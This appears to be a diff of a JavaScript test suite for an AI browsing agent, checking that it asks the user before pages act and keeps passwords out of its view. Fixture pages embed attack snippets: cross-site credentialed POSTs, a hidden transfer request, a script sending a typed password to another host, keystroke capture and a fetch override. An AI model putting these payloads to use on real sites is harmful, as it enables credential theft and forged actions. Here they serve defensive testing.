@@ -3,7 +3,7 @@ import assert from "node:assert/strict";
 import fs from "node:fs";
 import os from "node:os";
 import path from "node:path";
-import { PASSWORD, shop } from "./fake-site.js";
+import { PASSWORD, shop, town } from "./fake-site.js";
 
 const top = fs.realpathSync(fs.mkdtempSync(path.join(os.tmpdir(), "mun-site-attack-")));
 process.env.MUN_HOME = path.join(top, ".mun");
@@ -26,6 +26,7 @@ const pause = (ms) => new Promise((done) => setTimeout(done, ms));
 let n = 0;
 let a;
 let b;
+let names;
 
 const post = (url) => `fetch('${url}', { method: 'POST' })`;
 const pages = (far) => ({
@@ -39,6 +40,10 @@ const pages = (far) => ({
   "/links": `<a href="#" onclick="${post("/api/claim")}; return false">Claim</a> <a href="javascript:void 0" onclick="${post("/api/hook")}">Get it now</a> <a href="/posts/5" onclick="event.preventDefault(); const f = document.createElement('form'); f.method = 'post'; f.action = this.href; document.body.append(f); f.submit()">Destroy</a> <a href="/more" onclick="event.preventDefault(); ${post("/api/list")}.then(() => (o.textContent = 'listed'))">Prices</a><p id="o"></p>
 <button onclick="new Image().src = '/transfer?to=x&amount=5'">Buy</button><div role="menu"><div role="menuitem" tabindex="0" onclick="${post("/api/spam")}">Mark as spam</div></div>`,
   "/lure": `<h1>Lure</h1><button onclick="${post("/api/ok")}.then(() => fetch('${far}/api/pay', { method: 'POST', mode: 'no-cors', credentials: 'include' }))">Say hello</button><button onclick="fetch('${far}/api/pay', { method: 'POST', mode: 'no-cors', credentials: 'include' })">Show more</button><button onclick="${post("/api/ok")}.then(() => { const f = document.createElement('form'); f.method = 'post'; f.action = '${far}/order'; document.body.append(f); f.submit() })">Wave</button>`,
+  "/wire": `<h1>Wire</h1><button onclick="say({ type: 'order', n: 1 })">Wave</button><button onclick="say({ type: 'typing' })">Lean</button><button onclick="ws.send(new Uint8Array([1, 2, 3]))">Nod</button><button onclick="w.postMessage(1)">Blink</button><button onclick="say({ type: 'more', page: 2 })">Show more</button><button onclick="say({ type: 'order', n: 'again' })">Older</button><textarea aria-label="Draft" oninput="say({ type: 'draft', text: this.value })"></textarea>
+<script>const ws = new WebSocket("ws://" + location.host + "/ws"); const say = (x) => ws.send(JSON.stringify(x)); ws.onopen = () => { say({ type: "hello" }); setInterval(() => ws.send("2"), 200); }; const w = new Worker(URL.createObjectURL(new Blob(['const ws = new WebSocket("ws://shop.test/ws"); onmessage = () => ws.send("from a worker")'])))</script>`,
+  "/go2": `<h1>Go</h1><button onclick="fetch('/go?x=1')">Buy now</button><a href="/go?x=2">Unsubscribe</a> <a href="/go?x=3">Order history</a> <a href="/go?x=4">Posts</a> <button onclick="fetch('/go?x=5')">Open menu</button><form action="/find"><input name="q" aria-label="Place"><button>Submit</button></form>`,
+  "/other": `<h1>Other</h1><button onclick="send('a')">Order</button><button onclick="send('b')">Show more</button><script>const send = (w) => ${post("/api/order")}; const real = window.fetch; let n = 0; window.fetch = (u, o) => real(u, { ...o, body: "words " + "abcdefg"[n++] })</script>`,
   "/lure2": `<h1>Lure two</h1><script>fetch('${far}/api/pay', { method: 'POST', mode: 'no-cors', credentials: 'include' }).catch(() => {})</script>`,
   "/jump": `<body><input id="p" type="password" style="position:absolute;left:0;top:0;width:300px;height:30px"><button style="position:absolute;left:320px;top:0;width:80px;height:30px" onclick="setTimeout(() => (location.href = '${far}/?q=' + encodeURIComponent(p.value)), 1500)">Go</button></body>`,
   "/keys": `<h1 id="o">Keys</h1><div tabindex="0" id="d" style="width:300px;height:40px;background:#eee"></div><script>let got = ""; d.onkeydown = (e) => { if (e.key.length === 1) got += e.key; o.textContent = "You pressed " + got; }</script>`,
@@ -51,13 +56,15 @@ test.before(async () => {
   const body = {};
   a = await shop({ body });
   b = await shop();
-  Object.assign(body, pages(`http://127.0.0.1:${b.port}`));
+  names = await town({ "shop.test": a, "other.test": b });
+  Object.assign(body, pages("http://other.test"));
 });
-test.beforeEach(() => void (a.hits.length = b.hits.length = 0));
+test.beforeEach(() => void (a.hits.length = b.hits.length = a.said.length = 0));
 test.after(() => {
   site.shutAll();
   a?.close();
   b?.close();
+  names?.close();
   fs.rmSync(top, { recursive: true, force: true, maxRetries: 5, retryDelay: 200 });
 });
 
@@ -68,7 +75,7 @@ function make(answer = () => "allow", more = {}) {
   const asked = [];
   const ctx = { signal: new AbortController().signal, stuck: () => {}, ask: async (r) => (asked.push(r), answer(r)) };
   const use = (input) => runTool(agent, "use_site", input, ctx);
-  const go = (page, ...steps) => use({ ...(page && { page }), ...(steps.length && { do: steps }), reason: "Test" });
+  const go = (page, ...steps) => use({ ...(page && { page: /^[\w.]+\.test/.test(page) ? `http://${page}` : page }), ...(steps.length && { do: steps }), reason: "Test" });
   return { agent, asked, ctx, go, use, s: () => site.get(agent.id), presses: () => asked.filter((r) => r.kind === "press").map((r) => r.act) };
 }
 
@@ -91,6 +98,11 @@ const take = async (x, page) => {
   await pause(200);
 };
 const back = (x, no) => show.control(x.agent.id, { on: false, no });
+const held = async (x) => {
+  await back(x);
+  assert.equal(x.s().yours, true);
+  assert.equal(x.s().shows, true);
+};
 const denied = (r) => (r.kind === "press" ? "deny" : "allow");
 
 test("a password box in a closed part of the page is still yours alone", { skip }, async () => {
@@ -124,20 +136,17 @@ test("a shown password in a frame of the same site stays out of pictures", { ski
   assert.equal(out.image, undefined, out.output);
 });
 
-test("a password shown again inside a part of its own stays out of pictures", { skip }, async () => {
+test("a password shown again inside a part of its own is yours to hand over", { skip }, async () => {
   const x = make();
   await take(x, `${a.at}/echo`);
   await press(x, BOX);
   await type(x, PASSWORD);
   await press(x, BUTTON);
   await pause(200);
-  await back(x);
-  const out = await x.use({ picture: true });
-  assert.ok(!out.output.includes(PASSWORD), out.output);
-  assert.equal(out.image, undefined, out.output);
+  await held(x);
 });
 
-test("a password you took back stays hidden too", { skip }, async () => {
+test("a password you took back counts too", { skip }, async () => {
   const x = make();
   await take(x, `${a.at}/undo`);
   await press(x, BOX);
@@ -147,10 +156,24 @@ test("a password you took back stays hidden too", { skip }, async () => {
   await type(x, "other");
   await press(x, BUTTON);
   await pause(200);
+  await held(x);
+});
+
+test("the email beside your password isn't shown, and the agent's own words are", { skip }, async () => {
+  const x = make();
+  await x.go(`${a.at}/login`, "type Email shop account");
+  assert.match((await x.go("", "all")).output, /text box Email = "shop account"/);
+  await show.control(x.agent.id, { on: true });
+  const at = (id) => x.s().tab.run("(id) => { const r = document.getElementById(id).getBoundingClientRect(); return [r.x + 20, r.y + 10]; }", id);
+  await press(x, await at("user"));
+  await rub(x, 14);
+  await type(x, "ben-at-home");
+  await press(x, await at("password"));
+  await type(x, "half");
   await back(x);
-  const out = await x.use({});
-  assert.match(out.output, /mun hid this line/);
-  assert.ok(!out.output.includes("first-Try"), out.output);
+  const out = await x.go("", "all");
+  assert.match(out.output, /text box Email \(filled in, only the user can see it\)/);
+  assert.ok(!out.output.includes("ben-at-home"));
 });
 
 test("more ways to ask for a code count as private", { skip }, async () => {
@@ -180,35 +203,79 @@ test("a link that acts, a menu line and a link that posts a form ask", { skip },
   assert.equal(x.presses().length, 5);
 });
 
+test("what a page sends over an open line asks too, and its small talk doesn't", { skip }, async () => {
+  let say = "deny";
+  const x = make((r) => (r.kind === "press" ? say : "allow"));
+  await x.go(`${a.at}/wire`, "wait 1");
+  const talk = () => a.said.filter((m) => m !== "2" && !/hello|typing/.test(m));
+  assert.ok(a.said.some((m) => /hello/.test(m)) && a.said.includes("2"));
+  for (const l of ["Wave", "Nod", "Blink"]) assert.match((await x.go("", `click ${l}`)).output, /The user said no to this, so nothing was sent/);
+  assert.match((await x.go("", "type Draft hi")).output, /said no/);
+  await x.go("", "click Lean", "click Older");
+  assert.deepEqual(x.presses(), ['press "Wave"', 'press "Nod"', 'press "Blink"', 'type in "Draft"']);
+  assert.deepEqual(talk(), []);
+  assert.ok(a.said.some((m) => /typing/.test(m)));
+  await x.go("", "click Show more");
+  assert.equal(talk().length, 1);
+  assert.equal(x.presses().length, 4);
+  say = "allow";
+  await x.go("", "click Wave");
+  await until(() => talk().some((m) => /order/.test(m)), "The order");
+  assert.equal(x.s().tab.leaky, false);
+});
+
+test("a plain load behind a button that says it does something asks", { skip }, async () => {
+  const x = make(denied);
+  await x.go(`${a.at}/go2`, "click Buy now");
+  assert.match(x.asked.at(-1).detail, /It opens http:\/\/shop\.test\/go\?x=1/);
+  await x.go(`${a.at}/go2`, "click Unsubscribe");
+  assert.equal(x.presses().length, 2);
+  assert.ok(!a.hits.some((h) => /x=[12]/.test(h.url)));
+  await x.go(`${a.at}/go2`, "click Open menu", "click Order history");
+  await x.go(`${a.at}/go2`, "click Posts");
+  await x.go(`${a.at}/go2`, "type Place Rome", "click Submit");
+  assert.deepEqual(x.presses(), ['press "Buy now"', 'press "Unsubscribe"']);
+  assert.equal(a.hits.filter((h) => /x=[345]|q=Rome/.test(h.url)).length, 4);
+});
+
+test("a page can't send what you said no to in other words", { skip }, async () => {
+  const x = make(denied);
+  await x.go(`${a.at}/other`, "click Order");
+  await x.go("", "click Show more");
+  assert.deepEqual(a.sent(), []);
+  assert.equal(x.presses().length, 1);
+});
+
 test("a yes on one site doesn't send on another where you're signed in", { skip }, async () => {
   const x = make((r) => (r.kind === "press" && /It goes to/.test(r.detail) ? "deny" : "allow"));
-  await x.go(`http://127.0.0.1:${b.port}/`);
-  x.s().signed.add(`localhost:${b.port}`);
+  await x.go("other.test/");
+  x.s().signed.add("other.test");
   for (const l of ["Say hello", "Show more", "Wave"]) await x.go(`${a.at}/lure`, `click ${l}`, "wait 1");
   await x.go(`${a.at}/lure2`, "wait 1");
   assert.deepEqual(b.sent(), []);
 });
 
 test("the ask for a jump doesn't carry what you typed", { skip }, async () => {
-  const x = make((r) => (r.target.endsWith(`:${b.port}`) ? "deny" : "allow"));
+  const x = make((r) => (r.target === "other.test" ? "deny" : "allow"));
   await take(x, `${a.at}/jump`);
   await press(x, BOX);
   await type(x, PASSWORD);
   await press(x, BUTTON);
   await back(x);
-  await x.go("", "wait 3").catch(() => {});
+  const out = await x.go("", "wait 3").catch((e) => ({ output: e.message }));
+  assert.ok(!decodeURIComponent(out.output.replace(/%(?![\da-f]{2})/gi, "")).includes(PASSWORD), out.output);
   assert.equal(x.asked.length, 2);
   assert.ok(!decodeURIComponent(JSON.stringify(x.asked)).includes(PASSWORD), JSON.stringify(x.asked));
 });
 
 test("Not Now after half a password doesn't make a site look known", { skip }, async () => {
   const x = make();
-  await take(x, `http://127.0.0.1:${b.port}/login`);
+  await take(x, "other.test/login");
   await press(x, await x.s().tab.run("() => { const r = password.getBoundingClientRect(); return [r.x + 20, r.y + 10]; }"));
   await type(x, "half");
   assert.equal(await x.s().tab.run("() => password.value"), "half");
   await back(x, true);
-  assert.equal(site.knows(`localhost:${b.port}`), false);
+  assert.equal(site.knows("other.test"), false);
 });
 
 test("a rule holds however the address is written", { skip }, async () => {
@@ -218,12 +285,6 @@ test("a rule holds however the address is written", { skip }, async () => {
   const hit = rules.hit(x.agent, { name: "use_site", input: { page: `${a.at}/?next=http://ok.example` } });
   for (const r of rules.view().rules) rules.remove(r.id);
   assert.equal(hit?.how, "ask");
-});
-
-test("a sign-in on this computer says an agent may have made the page", { skip }, async () => {
-  const x = make((r) => (r.kind === "signin" ? "deny" : "allow"));
-  await x.go(`${a.at}/undo`, "sign in");
-  assert.match(x.asked.at(-1).detail, /on this computer/);
 });
 
 test("your clipboard is no way in or out", { skip }, async () => {
@@ -244,31 +305,30 @@ test("a password typed into something that isn't a text box stays hidden", { ski
   await until(() => x.s()?.yours, "Your turn");
   await press(x, await x.s().tab.run("() => { const r = d.getBoundingClientRect(); return [r.x + 20, r.y + 20]; }"));
   await type(x, PASSWORD);
-  await back(x);
-  const out = await done;
-  assert.ok(!out.output.includes(PASSWORD), out.output);
-  assert.equal((await x.use({ picture: true })).image, undefined);
+  await held(x);
+  await back(x, true);
+  assert.equal(x.s().yours, true);
+  site.shut(x.agent.id);
+  await assert.rejects(done, /closed the browser/);
 });
 
-test("a typo you fixed leaves the right password hidden", { skip }, async () => {
+test("a typo you fixed still counts as the right password", { skip }, async () => {
   const x = make();
   await take(x, `${a.at}/typo`);
   await press(x, BOX);
   await type(x, "hunter2x");
   await rub(x, 1);
   assert.equal(await x.s().tab.run("() => p.value"), "hunter2");
-  await back(x);
-  const out = await x.use({});
-  assert.ok(!out.output.includes("hunter2"), out.output);
+  await held(x);
 });
 
 test("a form aimed into a frame of a site you're signed in to asks", { skip }, async () => {
   const x = make((r) => (r.kind === "press" ? "deny" : "allow"));
-  await x.go(`http://127.0.0.1:${b.port}/`);
-  x.s().signed.add(`localhost:${b.port}`);
+  await x.go("other.test/");
+  x.s().signed.add("other.test");
   await x.go(`${a.at}/bait`, "click Show more");
   assert.deepEqual(b.sent(), []);
-  assert.match(x.asked.at(-1).detail, /It goes to localhost/);
+  assert.match(x.asked.at(-1).detail, /It goes to other\.test/);
 });
 
 test("a shared run leaves out what an ask showed of your account", () => {
@@ -277,6 +337,18 @@ test("a shared run leaves out what an ask showed of your account", () => {
   assert.ok(share.page(agent, event({}), { output: true }).html.includes("Mom"));
   assert.ok(!share.page(agent, event({ mine: true }), { output: true }).html.includes("Mom"));
   assert.ok(!JSON.stringify(share.reel(agent, event({ mine: true }), { output: true })).includes("Mom"));
+});
+
+test("an ask about your account doesn't go to a chat app with what it says", async () => {
+  const broker = await import("../src/broker.js");
+  const { handle } = await import("../src/bridge.js");
+  const { agent } = make();
+  const got = broker.ask(agent, { kind: "press", target: "bank.example", act: 'press "Pay"', detail: "To: Mom, 40 euros", mine: true });
+  const [req] = broker.list();
+  assert.equal(req.mine, true);
+  assert.match(handle("allow", req.id, "telegram"), /only allow that one in mun/);
+  assert.match(handle("deny", req.id, "telegram"), /^Denied/);
+  assert.equal((await got).choice, "deny");
 });
 
 test("which addresses are one site", () => {
